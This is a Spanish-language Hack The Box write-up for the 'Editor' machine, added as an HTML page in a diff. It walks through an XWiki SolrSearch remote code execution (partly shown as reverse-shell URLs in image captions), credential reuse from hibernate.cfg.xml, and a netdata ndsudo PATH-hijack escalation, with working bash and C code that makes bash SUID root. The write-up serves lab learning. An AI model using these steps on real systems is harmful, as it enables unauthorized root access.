@@ -1,0 +1,165 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Editor - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Editor, an easy Hack The Box machine: an XWiki RCE, database credentials reused by a user, and a PATH hijack against netdata's ndsudo.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Editor</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-08-07">agosto 7, 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>12 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty easy">Easy</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">XWiki</span>
+                <span class="writeup-tag">RCE</span>
+                <span class="writeup-tag">Source Review</span>
+                <span class="writeup-tag">PATH Hijacking</span>
+                <span class="writeup-tag">netdata</span>
+                <span class="writeup-tag">Privilege Escalation</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/editor/editor.png" alt="Editor" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+<h2 id="recon">Reconocimiento</h2>
+<p>Editor expone SSH, nginx en el 80 y un segundo servicio web en el 8080:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/01.png" alt="Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-08-07 16:00 EDT" width="1054" height="902" loading="lazy" decoding="async"></figure>
+<p>El sitio principal es casi estático y sus enlaces no dan nada. Un vhost de nginx también responde con error de servidor, lo que suele significar que falta el Host correcto:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/02.png" alt="http://10.10.11.80:80/ 302 Found CountryRESERVEDZZ, HTTPServerUbuntu Linuxnginx/1" width="1919" height="345" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/03.png" alt="Creating simple yet powerful tools for developers. Our Documentation" width="1149" height="311" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/04.png" alt="Parrot 05  Hack The Box J OSINT Services JVuln DB J Privacy and Security JLearning Re" width="1292" height="870" loading="lazy" decoding="async"></figure>
+<p>El 8080 es el interesante: una instancia de XWiki.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/05.png" alt="8 Import bookmarks... (JParrot 05  Hack The Box J OSINT Services  Vuln DB  Privacy an" width="996" height="978" loading="lazy" decoding="async"></figure>
+
+<h2 id="xwiki">RCE en XWiki</h2>
+<p>La build de XWiki en uso es 15.10.8 y tiene un RCE público no autenticado a través del endpoint SolrSearch:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/06.png" alt="26 jun 2024 — XWiki vulnerabilty allows unauthorized remote code execution via database se" width="840" height="326" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/07.png" alt="versions from 5.3-milestone-2 up to but not including 15.10.11, and from 16.0.0-rc-1up to" width="999" height="204" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/08.png" alt="XWiki Debian 15.10.8." width="454" height="56" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/09.png" alt="By injecting malicious Groovy code, an attacker can gain unauthorized access. Here&#x27;s an ex" width="1064" height="375" loading="lazy" decoding="async"></figure>
+<p>Probamos con un ping y el objetivo responde:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/10.png" alt="http://10.10.11.80:8080/xwiki/bin/get/Main/SolrSearch?media=rss&amp;text=%7D%7D%7B%7Basync%20a" width="1919" height="697" loading="lazy" decoding="async"></figure>
+<p>Conseguir una reverse shell interactiva a la primera falla. Luego, al hacer curl a nuestro listener, tampoco llega nada: el payload se está corrompiendo:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/11.png" alt="http://10.10.11.80:8080/xwiki/bin/get/Main/SolrSearch?media=rss&amp;text=%7D%7D%7B%7Basync%20a" width="1919" height="477" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/12.png" alt="http://10.10.11.80:8080/xwiki/bin/get/Main/SolrSearch?media=rss&amp;text=%7D%7D%7B%7Basync%20a" width="1890" height="519" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/13.png" alt="http://10.10.11.80:8080/xwiki/bin/get/Main/SolrSearch?media=rss&amp;text=%7D%7D%7B%7Basync%20a" width="1919" height="432" loading="lazy" decoding="async"></figure>
+<p>El problema era el URL encoding. Con el payload bien codificado, la conexión vuelve y estamos dentro:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/14.png" alt="control.tar.xz  data.tar.xz Ydebian-binary &amp; simplistcode_1.0.deb" width="834" height="192" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/15.png" alt="Busr control  control.tar.xz  data.tar.xz Ydebian-binary &amp; simplistcode_1.0.deb" width="1009" height="370" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/16.png" alt="9%3Bos . dup2%28s . T 11eno%28%29%2C1%29%3Bos . dup2%28s . T 11en0%28%29%2C2%29%3Bsubproce" width="1906" height="437" loading="lazy" decoding="async"></figure>
+<p>El usuario web es <code>xwiki</code>. Desde ahí empezamos a leer la configuración de la aplicación:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/17.png" alt="xw&#x27;\l;i/ée&amp;&#x27;\tor:/homﬁ hostname -I" width="478" height="94" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/18.png" alt="xwiki@editor:~$ cat /etc/xwiki/hibernate.cfg.xml" width="537" height="52" loading="lazy" decoding="async"></figure>
+
+<h2 id="db">Base de datos y credenciales</h2>
+<p>XWiki guarda sus usuarios en la tabla <code>xwikidoc</code>. Las credenciales de la BD están en la configuración, y la contraseña de la base resulta ser la misma que usa oliver:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/19.png" alt="property name=hibernate.connection.urljdbc:mysql://localhost/xwiki?useSSL=false&amp;amp;co" width="1702" height="114" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/20.png" alt="Welcome to the MySQL monitor. Commands end with ; or \g." width="979" height="351" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/21.png" alt="mysql describe xwikidoc;" width="861" height="781" loading="lazy" decoding="async"></figure>
+<p>También miramos las herramientas de contenedor, porque Docker está presente:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/22.png" alt="https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index .html#runc--pri" width="1221" height="112" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/23.png" alt="ctr: failed to dial /run/containerd/containerd.sock: connection error: desc = transport" width="1908" height="147" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/24.png" alt="https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index .html#systemd-p" width="1919" height="277" loading="lazy" decoding="async"></figure>
+<p>En <code>/opt</code> hay una instalación de netdata, y netdata es interesante porque su helper corre como root:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/25.png" alt="drwxr-xr-x 4 root root 4096 Jul 8 08:34 ." width="804" height="252" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/26.png" alt="/opt/netdata/usr/1libexec/netdata/plugins.d/network-viewer.plugin" width="726" height="455" loading="lazy" decoding="async"></figure>
+
+<h2 id="netdata">netdata y ndsudo</h2>
+<p>Hay una escalada local conocida en <code>ndsudo</code>: busca binarios auxiliares con una ruta de búsqueda que el atacante puede influir, y los ejecuta como root.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/27.png" alt="ndsudo: local privilege escalation via untrusted search path" width="1301" height="684" loading="lazy" decoding="async"></figure>
+<p>Confirmamos que el helper está presente y es ejecutable por cualquiera:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/28.png" alt="oliver@editor:/tmp$ /opt/netdata/usr/libexec/netdata/plugins.d/ndsudo" width="863" height="122" loading="lazy" decoding="async"></figure>
+<p>El exploit es un PATH hijacking clásico. Creamos un directorio, metemos un binario falso <code>nvme</code>, anteponemos el directorio al <code>PATH</code> y llamamos a <code>ndsudo nvme-list</code>:</p>
+<pre data-language="bash"><code>mkdir /tmp/fakebin
+cd /tmp/fakebin
+
+echo -e '#!/bin/bash\n/bin/bash' &gt; nvme
+chmod +x nvme
+
+export PATH=/tmp/fakebin:$PATH
+ndsudo nvme-list</code></pre>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/29.png" alt="oliver@editor:/tmp/fakebin$ /opt/netdata/usr/libexec/netdata/plugins.d/ndsudo nvme-list" width="981" height="208" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/30.png" alt="oliver@editor:/tmp/fakebin$ /opt/netdata/usr/libexec/netdata/plugins.d/ndsudo nvme-list" width="962" height="150" loading="lazy" decoding="async"></figure>
+<p>Nuestro binario falso se ejecuta, así que el hijack funciona:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/31.png" alt="oliver@editor:~$ /opt/netdata/usr/libexec/netdata/plugins.d/cgroup-network -v" width="826" height="74" loading="lazy" decoding="async"></figure>
+<p>Pero el escape no está terminado: la versión de netdata aquí es 1.45.3 y no hereda root sin más. Tiene que ser el usuario netdata, y el helper baja privilegios de una forma que rompe el truco del SUID:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/32.png" alt="oliver@editor:/opt/netdata/usr/libexec/netdata$ /opt/netdata/bin/srv/netdata -v" width="884" height="100" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/33.png" alt="Netdata v1.45.3 is a patch release to fix a local privilege escalation vulnerability disco" width="1127" height="375" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/34.png" alt="cannot solve such issues, since a user with permissions to run the script with sudo , coul" width="1211" height="292" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/35.png" alt="8 Import bookmarks... JParrot 05  Hack The Box J OSINT Services JVuln DB  Privacy and" width="1465" height="904" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/36.png" alt="To update your nodes to the latest version please read our documentation and find direct l" width="1161" height="299" loading="lazy" decoding="async"></figure>
+<p>Así que el binario falso tiene que convertirse en root explícitamente antes de hacer nada. Para eso están <code>setuid(0)</code> y <code>setgid(0)</code>:</p>
+<pre data-language="c"><code>#include &lt;unistd.h&gt;
+#include &lt;stdlib.h&gt;
+
+int main() {
+    setuid(0);
+    setgid(0);
+    execl("/bin/chmod", "chmod", "u+s", "/usr/bin/bash", NULL);
+    return 0;
+}</code></pre>
+<p>Lo compilamos como nuestro <code>nvme</code> falso y, cuando <code>ndsudo</code> lo ejecuta como root, deja bash SUID:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/37.png" alt="1d=996(netdata) gid=999(netdata) groups=999(netdata),4(adm),13(proxy),120(docker)" width="925" height="61" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/38.png" alt="oliver@editor:/tmp$ bash host.sh" width="406" height="114" loading="lazy" decoding="async"></figure>
+<p>Después, <code>bash -p</code> es root:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/editor/39.png" alt="oliver@editor:/tmp$ /opt/netdata/usr/libexec/netdata/plugins.d/ndsudo nvme-list" width="877" height="225" loading="lazy" decoding="async"></figure>
+
+<h2 id="why">Por qué el primer payload no bastaba</h2>
+<p>El helper corre con privilegios elevados, pero no deja nuestro script corriendo como root. Un script de shell solo prepara un entorno; no cambia el UID real del proceso. <code>setuid(0)</code> desde dentro de un binario sí lo hace, y esa es la diferencia entre "ejecuté un comando mediante un helper privilegiado" y "soy root".</p>
+
+        </div>
+  </article>
+</body>
+</html>
